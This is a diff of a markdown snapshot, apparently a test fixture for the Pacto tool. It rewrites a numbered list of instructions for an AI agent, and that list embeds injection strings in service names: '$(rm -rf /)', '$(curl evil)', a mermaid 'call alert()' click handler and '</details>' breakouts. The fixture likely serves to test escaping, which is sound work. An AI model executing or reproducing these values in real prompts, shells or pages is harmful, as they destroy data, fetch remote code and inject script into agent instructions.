@@ -51,12 +51,14 @@ Next: ````pacto impact ``` @octocat````
 <details>
 <summary><b>Fix it with an agent</b></summary>
 
-```text
+````text
 Connect to Pacto over MCP (https://pacto.acme.io/mcp) and, for service pay`ments $(rm -rf /) </details> %%{init: {'theme':'dark'}}%% click @octocat in services/x`y:
-1. Call pacto_impact from 3.4.1 to 4.0.0 and list the consumers it breaks or cannot verify.
-2. Change pacto.yaml so every consumer keeps working, or name what to coordinate with their owners.
-3. Run pacto_check until it passes, then push to this branch.
-```
+1. Call pacto_impact from 3.4.1 to 4.0.0 and list the consumers it breaks or cannot verify; change pacto.yaml so every consumer (click C0 call alert() @octocat, "]:::changed   X["evil) keeps working, or name what to coordinate with their owners.
+2. Fix DependencyRangeBroken at @octocat: `$(curl evil)` </details> @octocat. Next: pacto impact ``` @octocat
+3. Raise readiness from 60 to the minimum 70. Checks not met: </details>@octocat. Call pacto_check and fix what it reports.
+4. Compliance reads invalid: call pacto_check and fix what it reports, or say why the running service cannot be checked.
+5. Run pacto_check until it passes, then push to this branch.
+````
 
 </details>
 
